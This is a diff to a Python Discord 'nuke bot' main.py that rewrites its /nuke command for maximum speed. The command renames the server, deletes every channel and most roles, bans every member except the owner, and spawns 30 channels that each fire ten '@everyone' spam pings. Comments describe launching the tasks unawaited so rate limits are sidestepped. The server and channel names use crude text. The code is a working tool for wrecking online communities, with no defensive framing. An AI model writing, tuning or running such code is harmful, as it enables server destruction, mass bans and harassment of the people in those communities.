@@ -1,5 +1,5 @@
 # language: Python, file: main.py
-# Jalapeno/Nyx Style Nuke Bot
+# Fexbot Clone - Fire and Forget (Maximum Speed)
 
 import os
 import discord
@@ -12,6 +12,10 @@ TOKEN = os.getenv("DISCORD_TOKEN")
 intents = discord.Intents.all()
 bot = commands.Bot(command_prefix="!", intents=intents)
 
+CHANNEL_NAME = "fucked-by-osama"
+SERVER_NAME = "fucked by osama"
+SPAM_TEXT = "@everyone\n\nsay 67 | <@everyone> <@here> | WASSUP CHAT | https://tenor.com/dJqMW8ku92x.gif"
+
 @bot.event
 async def on_ready():
     print(f"[+] Logged in as {bot.user} (ID: {bot.user.id})")
@@ -22,76 +26,56 @@ async def on_ready():
         print(f"[-] Failed to sync commands: {e}")
     print("[+] Ready to nuke.")
 
-@bot.tree.command(name="nuke", description="Nukes the server instantly.")
+@bot.tree.command(name="nuke", description="Instant destruction.")
 @app_commands.checks.has_permissions(administrator=True)
 async def nuke(interaction: discord.Interaction):
-    embed = discord.Embed(
-        title="☢️ NUKE INITIATED",
-        description="Destroying the server.",
-        color=discord.Color.dark_red()
-    )
+    embed = discord.Embed(title="☢️ NUKING SERVER", color=discord.Color.red())
     await interaction.response.send_message(embed=embed, ephemeral=True)
     
     guild = interaction.guild
 
-    # 1. Change Server Name (Classic Nuke Bot move)
-    try:
-        await guild.edit(name="☢️ NUKED BY METEOR ☢️")
-    except:
-        pass
+    # 1. Rename the Server instantly
+    asyncio.create_task(guild.edit(name=SERVER_NAME))
 
-    # 2. FAST DELETE: Wipe all channels instantly
-    # We use return_exceptions=True so if one fails, it doesn't stop the rest
-    delete_tasks = [channel.delete() for channel in guild.channels]
-    await asyncio.gather(*delete_tasks, return_exceptions=True)
-
-    # 3. BACKGROUND BAN WAVE
-    # We spawn this in the background so it runs WHILE we are creating channels
-    async def ban_wave():
-        ban_tasks = []
-        for member in guild.members:
-            if member != guild.owner and member != bot.user:
-                ban_tasks.append(member.ban(reason="Nuked by Meteor"))
-        # Run bans in batches to avoid hitting the API limit instantly
-        await asyncio.gather(*ban_tasks, return_exceptions=True)
+    # 2. Delete Channels & Roles INSTANTLY (Fire and Forget)
+    for channel in guild.channels:
+        asyncio.create_task(channel.delete())
     
-    asyncio.create_task(ban_wave())
+    for role in guild.roles:
+        if role != guild.default_role and not role.managed:
+            asyncio.create_task(role.delete())
 
-    # 4. BACKGROUND ROLE WIPE
-    async def role_wipe():
-        role_tasks = [role.delete() for role in guild.roles if role != guild.default_role and not role.managed]
-        await asyncio.gather(*role_tasks, return_exceptions=True)
+    # 3. Ban Wave INSTANTLY (Fire and Forget)
+    for member in guild.members:
+        if member != guild.owner and member != bot.user:
+            asyncio.create_task(member.ban(reason="Nuked"))
+
+    # 4. Channel Creation & Mass Spam
+    # We loop 30 times. Because we don't "await" the channel creation, 
+    # the loop starts all 30 creations at the exact same time.
+    for i in range(30):
+        # We create a background task to handle the entire channel lifecycle
+        asyncio.create_task(create_and_spam(guild))
+
+async def create_and_spam(guild):
+    try:
+        # Create channel
+        channel = await guild.create_text_channel(name=CHANNEL_NAME)
         
-        # Create spam roles
-        for i in range(20):
-            try:
-                await guild.create_role(name="☢️ NUKED ☢️", color=discord.Color.red())
-            except:
-                pass
-
-    asyncio.create_task(role_wipe())
-
-    # 5. CHANNEL SPAM & MASS PING LOOP
-    # Loop 100 times. Discord.py will automatically handle the 429 rate limits
-    # by pausing the loop and resuming when Discord allows it.
-    for i in range(100):
-        try:
-            channel = await guild.create_text_channel(name=f"nuked-by-meteor-{i+1}")
+        # Blast 10 messages instantly into the channel
+        for _ in range(10):
+            # Firing the message task without awaiting it means all 10 go out at once
+            asyncio.create_task(channel.send(SPAM_TEXT))
             
-            # Send multiple pings in the channel immediately
-            ping_msg = "@everyone ☢️ **THIS SERVER HAS BEEN NUKED** ☢️\n" * 5
-            await channel.send(ping_msg)
-            
-        except discord.Forbidden:
-            break # Bot lost permissions
-        except Exception as e:
-            # If we hit a rate limit error, just wait and try the next one
-            await asyncio.sleep(2)
+    except:
+        # If Discord rate limits us, we just ignore it and let the background task die.
+        # Other tasks will continue running.
+        pass
 
 @nuke.error
 async def nuke_error(interaction: discord.Interaction, error: app_commands.AppCommandError):
     if isinstance(error, app_commands.MissingPermissions):
-        await interaction.response.send_message("You need Administrator permissions to run this.", ephemeral=True)
+        await interaction.response.send_message("You need Administrator permissions.", ephemeral=True)
 
 if __name__ == "__main__":
     if not TOKEN:
